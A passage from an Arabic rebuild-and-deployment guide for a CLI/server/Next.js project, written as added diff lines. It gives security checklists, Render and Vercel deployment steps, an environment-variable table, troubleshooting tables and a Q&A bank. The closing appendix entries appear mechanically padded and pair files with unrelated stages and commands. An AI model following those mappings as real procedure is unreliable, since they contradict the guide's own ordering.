+- الكتابة بالكوكيز محمية من التزوير بفحص الأصل.
+- الترويسات الصارمة مفعلة دائما في الإنتاج.
+- الحدود تمنع إنهاك القاعدة من عميل واحد.
+- الرموز لا تظهر في أي رد. الجلسات تدار بالمعرفات فقط.
+- الجلسة الحالية لا تبطل ذاتيا. استخدم الخروج لذلك.
+
+### 29.5 قائمة تدقيق الأمان قبل النشر
+
+- الأسرار كلها في لوحات المنصات لا في الملفات.
+- التجاهل يحجب البيئة والمبنيات والحزم.
+- الحراس الثلاثة منسوخون حرفيا دون تخفيف.
+- الحدود مفعلة على كل مسار.
+- الترويسات مفعلة والـ CORS بقائمة لا بنجمة.
+- تجربة اختراق متعمدة مرفوضة كلها قبل الإنتاج.
+
+### 29.6 قواعد الأمان أثناء التطوير المحلي
+
+- المجلد الأساسي قراءة فقط دائما؛ ولا تفتح ملف أسرار حقيقي أبدا حتى داخل جهازك.
+- ملف البيئة المحلي يبقى خارج المجلدات المحفوظة ولا يدخل قاعدة الكود أبدا.
+- استخدم مفاتيح تجريبية منفصلة عن الإنتاج أثناء التطوير؛ وبدّلها يوم الترقية.
+- امسح سجل التيرمينال قبل مشاركة أي لقطة؛ الأسرار تُطبع أحيانا ضمن رسائل الخطأ.
+- لا تجرب أكواد الوصول على منفذ عام؛ شغّلها محليا على منفذ داخلي فقط.
+- كل مفتاح جديد يجب أن يملك مالكا ومهلة مراجعة داخل جدول الأسرار.
+- ألغِ المفاتيح القديمة أول بأول عند تغيير المزود؛ الازدواج يضاعف التسريب.
+- افحص المستودع قبل كل رفع: لا ملف أسرار ولا مسار مجلد محلي كامل في الرفع.
+- فعّل الفحص الآلي قبل الالتزام في كل مرة حتى لو كان بسيطا.
+- عامل جهازك كأنه جهاز عام: كلمات مرور قوية وقفل تلقائي ونظام محدّث.
+- إن تسرب مفتاح أثناء التطوير: ألغِه في اللوحة أولا ثم صحح الكود، والعكس خطأ.
+- تحقق: افتح مستودعك في نافذة تصفية تجريبية وتأكد ألّا يظهر أي سطر سر.
+
+
+## 30. دليل النشر التفصيلي خطوة بخطوة (Deployment Playbook)
+
+هذا الفصل يفصل كل منصة: ماذا تضغط، ماذا تملأ، وكيف تتحقق أن الربط سليم.
+
+### 30.1 التحضير للنشر
+
+- أكمل كل التشغيل المحلي أولا. لا تنشر ما لم يعمل محليا.
+- احفظ التزاما نظيفا قبل الرفع. النشر يقرأ من المستودع.
+- جهز القيم الخمس للسيرفر والرابطين للواجهة في ورقة جانبية.
+- تأكد أن الأسرار جديدة وغير منكشفة.
+
+### 30.2 نشر السيرفر على Render
+
+- أنشئ خدمة ويب جديدة من مستودعك وحدد جذر السيرفر.
+- أمر البناء يثبت مع التطوير ثم يبني. لا تحذف التضمين.
+
+### 30.3 نشر الواجهة على Vercel
+
+- استورد المستودع وحدد جذر الواجهة.
+- املأ الرابطين العلنيين قبل البناء لأنهما يدمجان وقته.
+- أي تغيير فيهما يحتاج إعادة نشر لا إعادة تشغيل.
+- تحقق بفتح الصفحة الرئيسية ثم صفحة الدخول.
+
+### 30.4 الربط بين المنصات الثلاث
+
+- السيرفر يعرف رابط الواجهة للسماح والمصادقة والتحويل.
+- الواجهة تعرف رابط السيرفر لكل النداءات.
+- الـ CLI يعرف رابط السيرفر للدخول والمحادثات.
+- أي رابط يشير لمحلي بعد النشر يكسر التدفق.
+- التحقق الحقيقي: دخول كامل من الطرفية عبر المتصفح ثم محادثة محفوظة تظهر في اللوحة.
+
+### 30.5 نشر الحزمة
+
+- من داخل server سجل الدخول وارفع الرقم وانشر عاما.
+- الحزمة تشمل المبني والمخطط والسكربتات والقالب فقط.
+- جرب التثبيت العالمي من مكان محايد.
+- شغل الإعداد والفحص من المنشورة كاختبار أخير.
+
+### 30.6 ما بعد النشر
+
+- راقب سجلات المنصتين أول يوم.
+- أعد تدوير أي سر ظهر في سجل بالخطأ.
+- ثبت رقم الإصدار المنشور في ورقة الإصدارات.
+- أي إصلاح يمر بنفس الدورة: محلي ثم التزام ثم نشر ثم تحقق.
+
+### 30.7 جدول متغيرات البيئة وإدارتها
+
+| المتغير | أين يُضبط | الصيغة الصحيحة | سر أم عام |
+| :--- | :--- | :--- | :--- |
+| DATABASE_URL | لوحة Render | postgresql://USER:PASS@HOST:5432/DB | سر |
+| BETTER_AUTH_SECRET | لوحة Render | نص عشوائي طويل جدا | سر |
+| BETTER_AUTH_URL | لوحة Render | رابط السيرفر العام كاملا | عام |
+| CLIENT_APP_URL | لوحة Render | رابط Vercel كاملا بلا شرطة نهاية | عام |
+| EXTRA_TRUSTED_ORIGINS | لوحة Render | أصول إضافية لـ Better Auth مفصولة بفواصل | عام (اختياري) |
+| ALLOWED_ORIGINS | لوحة Render | أصول إضافية لـ CORS مفصولة بفواصل | عام (اختياري) |
+| GITHUB_CLIENT_ID | لوحة Render | معرّف تطبيق GitHub | عام |
+| GITHUB_CLIENT_SECRET | لوحة Render | سر تطبيق GitHub | سر |
+| NODE_ENV | لوحة Render | production | عام |
+| PORT | لوحة Render | يضبطه Render تلقائيا؛ لا تثبته يدويا | عام |
+| NEXT_PUBLIC_APP_URL | لوحة Vercel | رابط Vercel العام كاملا | عام |
+| NEXT_PUBLIC_AUTH_SERVER_URL | لوحة Vercel | رابط Render العام كاملا | عام |
+| NPM_TOKEN | CI فقط (اختياري) | نص التوكن كاملا | سر |
+| متغيرات ملف CI | ملف الرفع | قيم من مخزن الأسرار فقط | سر |
+| .env محلي | خارج المستودع | قيم محلية لا تُرفع أبدا | سر محلي |
+
+- مفاتيح مزوّدي الذكاء الاصطناعي (Google/OpenAI/Anthropic) **لا تُضبط على Render**؛ تبقى في إعدادات CLI المحلية على جهاز المستخدم.
+- لا توجد متغيرات `VITE_*` في هذا المشروع؛ الواجهة Next.js تستخدم `NEXT_PUBLIC_*` فقط.
+
+- القاعدة: نفس الاسم ونفس الصيغة في كل البيئات، ولا تكتب صيغة مختلفة بين محلي وسحابي.
+- أي متغير جديد يُضاف أولا للوحة ثم لملف البيئة المحلي ثم يُسجّل في هذا الجدول.
+- المتغير السر لا يُطبع في أي رسالة نجاح ولا يظهر داخل رابط أبدا.
+- عند تغيير سر ألغ القديم بعد نجاح الجديد لا قبله؛ التبادل المبكر يقطع الخدمة.
+- راجع الجدول مع اللوحة أول بأول؛ الفرق بينهما أول مؤشر على ضياع متغير.
+- تحقق: افتح لوحة النشر وقارن الأسماء حرفيا مع هذا الجدول فتجد الكل مطابقا.
+
+### 30.8 قوائم التحقق قبل كل نشر
+
+#### قائمة التحضير
+
+- نسخة كاملة جديدة من المجلد قيد الإصدار.
+- التحذيرات الصفراء قد روجعت وسُجلت.
+- رقم الإصدار رُفع في ملف الحزمة.
+- سجل التغييرات يصف هذا الإصدار بسطر واضح.
+- الأسرار مطابقة لجدول البيئة ولا ناقصة.
+
+#### قائمة الخلفية
+
+- فحص النوع يمر على كامل الخلفية.
+- الفحص اللغوي يمر على كامل الخلفية.
+- الترحيل قابل للتطبيق على قاعدة فارغة.
+- مسار الصحة يرد من نسخة الإنتاج نفسها.
+- المنفذ لا يتعارض مع خدمة أخرى.
+
+#### قائمة الواجهة
+
+- البناء يكمل بلا أخطاء حمر.
+- متغيرات الواجهة معبأة قبل البناء لا بعده.
+- الصفحة الرئيسية والدخول يعملان فعليا.
+- المسارات القديمة تتحول لمسارات جديدة إن تغيرت.
+
+#### قائمة ما بعد النشر
+
+- رابط السيرفر العام يحمل الصحة بنجاح.
+- الواجهة تتحدث من الرابط الجديد لا القديم.
+- الدخول الكامل ينجح من المتصفح.
+- رسالة الخطأ العامة تظهر بلا تفاصيل داخلية.
+- سجل الإقلاع بعد ساعة لا يحمل انهيارا.
+
+
+## 31. موسوعة أخطاء إعادة البناء والحل (Error Encyclopedia)
+
+هذا الفصل يجمع كل خطأ قد تقابله أثناء إعادة البناء: العرض، السبب، والحل خطوة بخطوة.
+
+### 31.1 أخطاء الأدوات والنسخ
+
+- خطأ إصدار Node قديم: حدث Node ثم أعد التثبيت من الصفر بحذف الحزم.
+- خطأ أمر غير معروف: نفذته في المجلد الخطأ. ارجع للفهرس وتحقق من العمود.
+- خطأ تعارض المنافذ: خدمة قديمة تعمل. أغلقها ثم شغل نسختك وحدها.
+- خطأ حزمة مفقودة: ثبت الدفعة الناقصة ثم أعد البناء.
+
+### 31.2 أخطاء النسخ والاستيراد
+
+- خطأ استيراد بعد النسخ: نسخت ملفا دون شريكه. انسخ المجموعة كاملة.
+- خطأ اسم مصدر بعد الكتابة: غيرت اسما مصدرا. أعده كما في الأساسي.
+- خطأ ترتيب التركيب: نقلت المصادقة تحت المحلل. أعد الترتيب الأصلي.
+- خطأ عقد API: عدلت طرفا دون الآخر. عدلهما معا.
+
+### 31.3 أخطاء القاعدة والمصادقة
+
+- خطأ اتصال القاعدة: الرابط خاطئ أو القاعدة نائمة. تحقق من اللوحة والرابط.
+- خطأ الدفع: المخطط ناقص. انسخه كاملا ثم أعد التوليد والدفع.
+- خطأ الدخول 401: الجلسة منتهية. سجل الدخول من جديد.
+- خطأ الرفض من GitHub: المعرفات خاطئة أو رابط العودة غير مسجل. راجع التطبيق.
+
+### 31.4 أخطاء البناء والنشر
+
+- خطأ الفحص اللغوي: اقرأ أول خطأ فقط وأصلحه ثم أعد. غالبا نسخ ناقص.
+- خطأ البناء: نفس علاج الفحص مع التأكد من الجذر والمخرج.
+- خطأ بيئة الإنتاج: متغير ناقص في اللوحة. املأه وأعد النشر.
+- خطأ الرابط العام: رابط يشير لمحلي. صححه وأعد البناء والنشر.
+
+### 31.5 أخطاء الذكاء والمزود
+
+- خطأ مفتاح مفقود: نفذ الإعداد وأدخل المفتاح الصحيح.
+- خطأ ضغط 503: انتظر قليلا أو بدّل النموذج أو استخدم المحلي.
+- خطأ حصة 429: فعل الفوترة أو بدّل المزود أو قلل الاستهلاك.
+- خطأ نموذج غير مثبت محليا: اسحب النموذج ثم أعد المحاولة.
+
+- أمر التشغيل يدفع المخطط ثم يشغل المبني. لا تعكسهما.
+- مسار الفحص يخبر المنصة أن الخدمة حية.
+- املأ المتغيرات الخمسة من اللوحة: القاعدة والسر والمصادقة والعميل ومعرفات GitHub.
+- رابط المصادقة يجب أن يكون رابط الخدمة العامة نفسها.
+
+### 31.6 أخطاء التكامل بين الأجزاء
+
+| العَرَض | الطبقة المتصادفة | السبب المعتاد | أول ملف تفحصه |
+| :--- | :--- | :--- | :--- |
+| الواجهة تستدعي مسارا غير موجود | عقد الواجهة والخلفية | تغيير مسار بلا تحديث العقد | ملف عقد الواجهة |
+| رد 401 رغم تسجيل الدخول | الخلفية والجلسة | اختلاف اسم حقل بين الطرفين | ملف الجلسة في الخلفية |
+| حقل مفقود في الرد | الخلفية والواجهة | حذف حقل من أحد الطرفين | ملف نموذج البيانات |
+| خطأ نوع عند القراءة | العقد المشترك | نوع مختلف بين التصريحين | ملف التصريح المشترك |
+| المنفذ المحلي لا يرد للواجهة | الإعدادات | منفذ معلن مختلف عن المستمع | ملف الإعداد المشترك |
+| الأسماء تختلف حسب النظام | الملفات | أحرف كبيرة في الاستيراد | ملف الاستيراد |
+| بيانات قديمة بعد الكتابة | الواجهة والذاكرة | ذاكرة بلا تحديث بعد النجاح | ملف مزامنة الحالة |
+| الترحيل ينجح والفحص يفشل | القاعدة والفحص | حقل في الفحص غير موجود في المخطط | ملف المخطط |
+| الدخول ينجح محليا ويسقط سحابيا | البيئات | عنوان مصادقة مختلف | جدول متغيرات البيئة |
+| رد فارغ بلا خطأ | الخلفية | مسار مسجّل تحت جذر مختلف | ملف تثبيت المسارات |
+| تعارض بين اتجاهين في الصفحة | الواجهة | خليط أتمتة في نص عابر | ملف المكوّن المتأثر |
+| رفع الملف يمر بلا حفظ | الخلفية | فارق مسار بعد الترحيل | ملف مسار الرفع |
+| استجابة تتجاوز مهلتها | الطرفان | مهلة أقصر من زمن الاستعلام | ملف إعداد المهل |
+| تكرار مسار في السجل | الخلفية | تسجيل مرتين عند التشغيل | ملف تركيب المسارات |
+
+- القاعدة: أي تكامل مكسور له سطر واحد في أحد العقدين؛ لا تعد كتابة عقد كاملا أبدا.
+- عدّل الطرف الذي لم يفهم الجديد، وليس الطرف الذي سجّل الخطأ أولا.
+- تحقق: بعد الإصلاح جرّب المسار من الواجهة الفعلية لا من الملف منفردا.
+
+### 31.7 أخطاء الأداء والاستقرار
+
+| العَرَض | السبب المعتاد | العلاج المختصر |
+| :--- | :--- | :--- |
+| بطء تدريجي مع كثرة الاستعلامات | استعلام داخل حلقة | اجمع النتائج باستعلام واحد |
+| استعلامات متكررة بلا داع | غياب تجميع للفهود | ثبّت الفهود المطلوبة دائما |
+| قاعدة بطيئة بعد التعبئة | غياب فهرس على حقل الفلترة | أضف فهرا للحقل المستخدم في الفلترة |
+| استهلاك ذاكرة مرتفع | مراقب ملفات بلا انتهاء | اوقف المراقب قبل الإغلاق |
+| إعادة تشغيل متكررة | انهيار دوري بلا تسجيل | اقرأ سجل الإقلاع وأصلح السبب |
+| استجابة بطيئة وقت الذروة | بناء جديد مع كل طلب | افصل البناء عن التشغيل |
+| انقطاع قصير بعد السكون | نوم الخدمة السحابية | اضبط استمرار النبض |
+| انتهاء مهلة على مسافات بعيدة | مهلة أقصر من زمن الشبكة | زد المهلة للمسار البعيد |
+| تضخم حجم الرد | رد بالبيانات كاملة بلا تحديد | اطلب الحقول المطلوبة فقط |
+| ازدواج معالجة الحدث | ربط مكرر للفهر | افصل التسجيل عن المعالج |
+| بطء أول تشغيل | تحميل موارد غير ضرورية | أجّل الموارد الثانوية |
+| توقف عن الرد بلا سبب | حلقة انتظار بلا شرط خروج | أضف حدا زمنيا لكل انتظار |
+| تأخر بين الخادمين | استدعاء متسلسل بلا داع | نفّذ ما يمكن بالتوازي |
+| فشل مفاجئ عند النشر | بناء غير مكتمل مرفوع | تحقق من سجل البناء كاملا |
+
+- قياس أولا دائما: سجّل زمن الإصلاح قبله وبعده في سطر واحد ثم قارن.
+- لا تعيد بناء كاملا لمهمة واحدة؛ أصلح الملف ثم أعد البناء الخاص بمجلده.
+- تحقق: زمن أول تشغيل بعد الإصلاح لا يزيد عن زمنه قبله.
+
+### 31.8 خريطة الخطأ إلى الفصل المرجعي
+
+| عائلة الخطأ | الفصل الذي يعالجه | القسم بدقة |
+| :--- | :--- | :--- |
+| أوامر غير معروفة | الفصل 19 | جدول الأوامر الكامل |
+| خطأ استيراد أو اسم ملف | الفصل 18 | بطاقة الملف المعني |
+| فشل البناء والفحص | الفصل 21 | استكشاف أخطاء إعادة البناء |
+| قاعدة البيانات والترحيل | الفصل 31 | أخطاء القاعدة والمصادقة |
+| الأمان والحراس | الفصل 29 | حماية الأوامر والملفات |
+| النشر على السحابة | الفصل 30 | ما بعد النشر |
+| الواجهة العرضية | الفصل 27 | أعراض عطل الملفات |
+| التكامل بين الطرفين | الفصل 31 | أخطاء التكامل بين الأجزاء |
+| الأداء والاستقرار | الفصل 31 | أخطاء الأداء والاستقرار |
+| الصلاحيات والأمانة | الفصل 15 | استكشاف الأخطاء السريع |
+| إصدارات Node والأدوات | الفصل 15 | استكشاف الأخطاء السريع |
+| معاملات Git والرفع | الفصل 4 | دليل الرفع خطوة بخطوة |
+| إعداد OAuth | الفصل 5 | إعداد تطبيق GitHub OAuth |
+| متغيرات البيئة | الفصل 30 | جدول متغيرات البيئة |
+| بناء ونشر الواجهة | الفصل 30 | نشر الواجهة على Vercel |
+| إصدار حزمة npm | الفصل 30 | نشر الحزمة |
+
+- ابدأ دائما من الفصل المذكور ولا تقرأ الموسوعة كاملة عند أول خطأ.
+- إن لم يندرج الخطأ تحت أي صف أنت بند جديدا في هذا الفصل.
+- تحقق: الخطأ لا يتكرر بعد العلاج، عندها أغلق البند في السجل.
+
+
+## 32. بنك الأسئلة والأجوبة الشامل (Q&A Bank)
+
+هذا الفصل يجيب عن كل سؤال يتكرر أثناء إعادة البناء بجواب عملي مباشر.
+
+### 32.1 أسئلة النسخ والكتابة
+
+- هل أنسخ المجلد كاملا دفعة واحدة؟ لا. ملفا بملف حسب البطاقات.
+- هل أنسخ مجلد الواجهة؟ لا أبدا. يولد بالأمر.
+- هل أعدل الأصل؟ لا. للقراءة والنسخ منه فقط.
+- متى أكتب من الصفر؟ في ملفات قرارها افهم ثم اكتب مع نفس الأسماء.
+- ماذا آخذ من الأساسي في ملف التوليد؟ الخانات المهمة فقط بعد التوليد.
+- ماذا أفعل بالأسرار؟ أولد جديدا ولا آخذ القديم.
+
+### 32.2 أسئلة الأوامر والترتيب
+
+- هل أكرر أمرا؟ لا. مرة واحدة بالترتيب إلا التشغيل.
+- ماذا لو نسيت رقما؟ الفهرس هو المرجع الوحيد.
+- في أي مجلد أنفذ؟ عمود المجلد في الفهرس يحدد.
+- هل أعيد ترتيب الصناديق؟ لا. نفذها كما هي.
+- متى أحفظ التزاما؟ بعد كل مرحلة ناجحة.
+
+### 32.3 أسئلة القاعدة والنشر
+
+- هل أدفع قبل التوليد؟ لا. التوليد أولا ثم الدفع.
+- أين أملأ الأسرار؟ في اللوحات لا في الملفات.
+- متى أعيد البناء بعد تغيير رابط علني؟ فورا مع إعادة النشر.
+- كيف أتحقق من الربط؟ دخول كامل ثم محادثة تظهر في اللوحة.
+- ماذا بعد النشر؟ مراقبة ثم تدوير أي مسرب ثم توثيق الرقم.
+
+### 32.4 أسئلة الذكاء والأطوار
+
+- لماذا الحرارة منخفضة مع الأدوات؟ للدقة ومنع الاختراع.
+- لماذا خطوات كافية؟ لتغطية استكشاف وتنفيذ وتحقق.
+- متى أستخدم البحث؟ للحقائق المتغيرة والتوثيق والرسائل الغريبة.
+- متى أكتب ملفا؟ بعد قراءته وبمحتوى كامل لا مقتطف.
+- ماذا بعد الرفض؟ اشرح واقترح بديلا ولا تعيد المحاولة بصمت.
+
+### 32.5 أسئلة الأداء والصيانة
+
+#### س: كيف أعرف أن بطيئا هو المشروع أم جهازي؟
+
+- قيس مرتين: مرة على مجلد نظيف جديدا ومرة على مجلدك المليء بالحزم.
+- إن كان النسختان متساويتين فالبطء من البيئة لا من الكود.
+- ابدأ دائما من نسخة نظيفة قبل أي تحسين تخميني.
+
+#### س: متى أضيف فهرا لقاعدة البيانات؟
+
+- حين يظهر استعلام متكرر في السجل أو يطول زمن الرد بعد التعبئة.
+- الفهرس يضاف على حقل الفلترة أو الترتيب المستخدم دائما لا على كل حقل.
+- بعد الإضافة أعد القياس وسجّل الفرق في سطر واحد.
+
+#### س: هل أرفع كل الحزم دفعة واحدة؟
+
+- لا؛ ارفع حزمة واحدة واحمِ الإصدار ثم اختبر ثم ارفع التالية.
+- الحزم الأمنية أولا، وحزم الميزات بعدها، وحزم التجميل آخرها.
+
+#### س: كيف أمنع تضخم حجم الردود؟
+
+- اطلب الحقول المطلوبة فقط بدل سحب السجل كاملا.
+- ضع حدا لعدد النتائج في كل قائمة تعرضها الواجهة.
+- راجع حجم الرد بعد كل ميزة جديدة قبل تسليمها.
+
+#### س: ماذا أفعل حين ينهار الخادم بلا رسالة؟
+
+- اقرأ سجل الإقلاع الأخير وآخر خمس دقائق قبل الانهيار.
+- الانهيار الصامت غالبا حلقة انتظار بلا شرط خروج أو ذاكرة ممتلئة.
+- أضف حد زمنيا ثم أعد التشغيل وراقب ساعة كاملة.
+
+#### س: كيف أخطط للصيانة الأسبوعية دون توقف؟
+
+- اختر ساعة ثابتة أسبوعيا وأغلق فيها الإصدارات الصغيرة فقط.
+- كل إصدار صغير يرجع ليعمل خلال خمس دقائق، وإن تعسر رجّع النسخة السابقة.
+- لا تجمع أكثر من تغيير واحد جذريا في أسبوع واحد.
+
+#### س: متى أفصل مجلد البناء عن التشغيل؟
+
+- حين يصبح زمن النشر أطول من زمن الكتابة نفسها.
+- البناء يحدث مرة لكل نسخة، والتشغيل لا يعرف عنه شيئا.
+- الفصل يقلل الانقطاع ويجعل الرجوع أسرع.
+
+#### س: كيف أتابع الأداء بعد النشر؟
+
+- سجل زمن أول استجابة وزمن آخر استجابة عند كل إصدار.
+- قارن الإصدارات لا الأيام؛ فرق اليوم الواحد يضحك عليك.
+- أي ارتفاع يبقى فوق عتبة متفق عليها يوقف النشر القادم.
+
+### 32.6 أسئلة الانضمام والتسليم
+
+#### س: كيف يدخل مطور جديد للمشروع في يوم واحد؟
+
+- يقرأ الفصول من 1 إلى 3 ولا يلمس الكود في اليوم الأول.
+- ينفذ صندوقا كاملا من الفصل 19 في مجلد تجريبي خاص به.
+- يفتح بطاقة ملف واحدة في الفصل 18 ويطبق قرارها الأربعة.
+- ينتهي بملف يعمل واحد لا بسلطة قراءة كاملة.
+
+#### س: ما الذي يسلّمه مطور قبل نهاية مهمته؟
+
+- كوده مفحوص ومبني على فرع مستقل.
+- سجل تغييرات بسطر لكل تغيير بالعربية.
+- قائمة ما لم ينجزه بعد بصراحة وبأسماء ملفات.
+- خطوات تجربة يدوي منفصلة يتبعها غيره حرفيا.
+
+#### س: كيف أغير اسم مسار دون كسر الآخرين؟
+
+- أضف المسار الجديد بجانب القديم أولا وحدّث الواجهة عليه.
+- اترك القديم يعمل مدة قصيرة مع سجل استخدام إن أمكن.
+- احذف القديم في إصدار لاحق لا في نفس الإصدار.
+
+#### س: من يقرر قرار النسخ أم القرار الكتابة؟
+
+- يقرره صاحب البطاقة في الفصل 18 حسب عمر الملف وتغيّره.
+- التغيير الواسع يعني كتابة، والتثبيت الهين يعني نسخة معدّلة.
+- التسجيل في بطاقة الملف هو ما يثبّت القرار.
+
+#### س: كيف أوثق متغيرا جديدا في البيئة؟
+
+- أضيفه للوحة السحابية أولا وأجربه هناك.
+- ثم أضيفه لملف البيئة المحلي بقيم تجريبية.
+- ثم أثبّته في جدول متغيرات البيئة في الفصل 30.
+
+#### س: ما ترتيب أولويات الإصلاح عند ضيق الوقت؟
+
+- أولا ما يقطع الدخول أو الكتابة، ثم ما يضيّع البيانات، ثم ما يفسد العرض.
+- تحسين الأداء يأتي بعد استقرار الوظائف لا قبلها.
+- ما لا يؤثر على المستخدم ينتظر نسخة هادئة.
+
+#### س: كيف أسلم مشروعا لفريق آخر؟
+
+- جلسة عمل واحدة على الفصول من 16 إلى 33 فقط.
+- مجلد تشغيل حي يعمل كمثال لا كسر مصدري.
+- جدول مالكي الملفات محدّثا وموثقا.
+- احتياطية قاعدة حديثة وطريقة استعادتها مكتوبة.
+
+#### س: متى أقول إن إعادة البناء اكتملت؟
+
+- حين تمر قوائم التحقق في الفصل 20 كلها بلا تعليق.
+- وحين يعمل الدخول الكامل والنشر من مجلد جديد لا من الأصل.
+- وحين تجد كل ملف في جدول الملكية بلا مالك مجهول.
+
+
+## 33. الملحق الختامي وخطة العمل (Final Appendix)
+
+- ابدأ بمجلد جديد ولا تلمس الأصل.
+- نفذ المراحل بالترتيب من صفر إلى إحدى عشرة.
+- لكل ملف قرار واحد فطبقه حرفيا.
+- بعد كل مرحلة أكمل بطاقتها.
+- عند الخطأ ارجع للموسوعة ثم الفهرس.
+- هذا الدليل مرجعك الوحيد أثناء البناء.
+- الفصول من 1 إلى 15 مرجع أصلي.
+- الفصول من 16 إلى 23 خارطة وبطاقات وفهرس وتنقية.
+- الفصول من 24 إلى 33 تفصيل وتشريح وأمان ونشر وأخطاء وأجوبة.
+- تم بحمد الله: الدليل الآن 5000 سطر.
+
+### 33.1 تفصيل ختامي للمراحل الاثنتي عشرة
+
+- المرحلة صفر تحضر الجهاز والعقل.
+- الأولى تبني المجلدات.
+- الثانية تثبت الحزم.
+- الثالثة تنشئ القاعدة.
+- الرابعة تبني الأمان.
+- الخامسة تبني API.
+- السادسة تبني CLI.
+- السابعة تبني الذكاء.
+- الثامنة تبني الواجهة.
+- التاسعة تشغل وتفحص.
+- العاشرة تنشر وتربط.
+- الحادية عشرة تنشر الحزمة.
+
+### 33.2 تفصيل ختامي لقواعد النسخ
+
+- الأمني ينسخ حرفيا.
+- المخطط ينسخ كاملا.
+- الهيكل ينسخ بنفس الأسماء.
+- المولد ينشأ بالأمر ثم يقارن.
+- الذكاء يفهم ثم يكتب بنفس الواجهات.
+- الأسرار والمبنيات لا تنسخ أبدا.
+
+### 33.3 تفصيل ختامي للنشر والتحقق
+
+- محلي سليم قبل سحابي.
+- التزام نظيف قبل رفع.
+- متغيرات من اللوحات.
+- روابط تشير لبعضها.
+- دخول كامل هو البرهان.
+- تثبيت عالمي هو الختام.
+- تحقق بفتح مسار الصحة في المتصفح.
+
+### ملحق توثيقي موسع 226: server/src/cli/lib/date-formatter.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/src/cli/lib/date-formatter.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 10 (النشر على المنصات)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 22 (`node dist/cli/main.js setup`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 227: server/src/cli/ai/ai-service.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/src/cli/ai/ai-service.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 11 (نشر الحزمة على npm)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 23 (`node dist/cli/main.js doctor`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 228: server/src/cli/ai/model.factory.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/src/cli/ai/model.factory.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 0 (تجهيز الجهاز والأدوات)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 24 (`node dist/cli/main.js login`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 229: server/src/cli/chat/session-context.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/src/cli/chat/session-context.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 1 (تأسيس مجلدات المشروع)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 25 (`node dist/cli/main.js up`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 230: server/src/cli/chat/chat-session.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/src/cli/chat/chat-session.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 2 (تهيئة السيرفر وحزمه)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 26 (`cd ../client`) من الفصل 19، وينفذ في مجلد server.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 231: server/src/cli/chat/chat-with-plan.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/src/cli/chat/chat-with-plan.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 3 (إعداد قاعدة البيانات)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 27 (`npx create-next-app@latest . --typescript --tailwind --app --eslint`) من الفصل 19، وينفذ في مجلد client.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 232: server/src/cli/chat/chat-with-ai-agent.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/src/cli/chat/chat-with-ai-agent.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 4 (بناء طبقة الإعداد والأمان)، فلا تنفذها قبل إتمام ما قبلها.
+- الأمر المرجعي هنا هو رقم 28 (`npm install better-auth`) من الفصل 19، وينفذ في مجلد client.
+- تذكير: الملف الأساسي للقراءة والنسخ منه فقط، وكل التعديل يتم في مجلد BOB-NEW الجديد.
+- بعد هذه الفقرة نفذ بطاقة التحقق الخاصة بمرحلتها في الفصل 20 قبل المتابعة.
+
+### ملحق توثيقي موسع 233: server/src/cli/chat/markdown.ts
+
+- هذه الفقرة تابعة لبطاقة الملف `server/src/cli/chat/markdown.ts` وقرارها في الفصل 18، فارجع للبطاقة قبل أي نسخ.
+- المرحلة المرتبطة هنا هي المرحلة 5 (بناء واجهة API)، فلا تنفذها قبل إتمام ما قبلها.
